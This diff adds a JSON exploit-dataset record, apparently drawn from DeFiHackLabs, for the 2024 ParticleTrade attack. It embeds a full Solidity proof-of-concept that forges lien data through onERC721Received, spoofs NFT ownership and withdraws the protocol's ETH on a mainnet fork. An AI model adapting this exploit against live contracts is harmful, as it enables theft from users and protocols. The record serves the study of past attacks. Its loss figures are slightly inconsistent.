@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240216_particletrade",
+  "slug": "particletrade_lackofvalidatio",
+  "vuln_type": "lack of validation data",
+  "protocol_name": "ParticleTrade",
+  "attack_date": "2024-02-16",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "ParticleTrade - lack of validation data - Lost: ~50k - Lost: ~50k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.24;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~50 $ETH\n// Attacker : https://etherscan.io/address/0x2c903f97ea69b393ea03e7fab8d64d722b3f5559\n// Attack Contract : https://etherscan.io/address/0xe55607b2967ddbe5fa9a6a921991545b8277ef8f\n// Vulnerable Contract : https://etherscan.io/address/0xe4764f9cd8ecc9659d3abf35259638b20ac536e4\n// Attack Tx : https://etherscan.io/tx/0xd9b3e229acc755881890394cc76fde0d7b83b1abd4d046b0f69c1fd9fd495ff6\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1758028270770250134\n\ninterface IParticleExchange {\n    function offerBid(\n        address collection,\n        uint256 margin,\n        uint256 price,\n        uint256 rate\n    ) external returns (uint256 lienId);\n    function swapWithEth(Lien calldata lien, uint256 lienId) external;\n    function onERC721Received(address, address from, uint256 tokenId, bytes calldata data) external returns (bytes4);\n    function withdrawAccountBalance() external;\n    function accountBalance(\n        address account\n    ) external returns (uint256 balance);\n\n    struct Lien {\n        address lender; // NFT supplier address\n        address borrower; // NFT trade executor address\n        address collection; // NFT collection address\n        uint256 tokenId;\n        /// NFT ID  (@dev: at borrower bidding, this field is used to store margin)\n        uint256 price; // NFT supplier's desired sold price\n        uint256 rate; // APR in bips, _BASIS_POINTS defined in MathUtils.sol\n        uint256 loanStartTime; // loan start block.timestamp\n        uint256 auctionStartTime; // auction start block.timestamp\n    }\n}\n\ncontract ContractTest is Test {\n    address zero = 0x0000000000000000000000000000000000000000;\n    IParticleExchange proxy = IParticleExchange(0x7c5C9AfEcf4013c43217Fb6A626A4687381f080D);\n    address Azuki = 0xB6a37b5d14D502c3Ab0Ae6f3a0E058BC9517786e;\n    address Reservoir = 0xC2c862322E9c97D6244a3506655DA95F05246Fd8;\n    address ParticleExchange = 0xE4764f9cd8ECc9659d3abf35259638B20ac536E4;\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    address ownerofaddr = address(proxy);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 19_231_445);\n        cheats.label(address(proxy), \"proxy\");\n        cheats.label(address(Azuki), \"Azuki\");\n        cheats.label(address(ParticleExchange), \"ParticleExchange\");\n        cheats.label(address(Reservoir), \"Reservoir\");\n    }\n\n    function testExploit() public {\n        payable(zero).transfer(address(this).balance);\n        emit log_named_decimal_uint(\"Attacker Eth balance before attack:\", address(this).balance, 18);\n        uint256 tokenId = 50_126_827_091_960_426_151;\n        uint256 tokenId2 = 19_231_446;\n        (uint256 lienId) = proxy.offerBid(address(this), uint256(0), uint256(0), uint256(0));\n        IParticleExchange.Lien memory lien = IParticleExchange.Lien({\n            lender: zero,\n            borrower: address(this),\n            collection: address(this),\n            tokenId: 0,\n            price: 0,\n            rate: 0,\n            loanStartTime: 0,\n            auctionStartTime: 0\n        });\n        uint256 amount = 0;\n        bytes memory bytecode = (abi.encode(lien, lienId, amount, Reservoir, zero, \"0x\"));\n        proxy.onERC721Received(zero, zero, tokenId, bytecode);\n\n        IParticleExchange.Lien memory lien2 = IParticleExchange.Lien({\n            lender: zero,\n            borrower: address(this),\n            collection: address(this),\n            tokenId: tokenId,\n            price: 0,\n            rate: 0,\n            loanStartTime: block.timestamp,\n            auctionStartTime: 0\n        });\n\n        bytes memory bytecode2 = (abi.encode(lien2, lienId, amount, Reservoir, zero, \"0x\"));\n        ownerofaddr = address(proxy);\n        proxy.onERC721Received(zero, zero, tokenId2, bytecode2);\n\n        proxy.accountBalance(address(this));\n        proxy.withdrawAccountBalance();\n\n        emit log_named_decimal_uint(\"Attacker Eth balance after attack:\", address(this).balance, 18);\n    }\n\n    function ownerOf(\n        uint256 tokenId\n    ) external returns (address owner) {\n        return ownerofaddr;\n    }\n\n    function safeTransferFrom(address from, address to, uint256 tokenId, bytes calldata _data) external {\n        ownerofaddr = address(0);\n        return;\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-02/ParticleTrade_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~50k"
+  }
+}
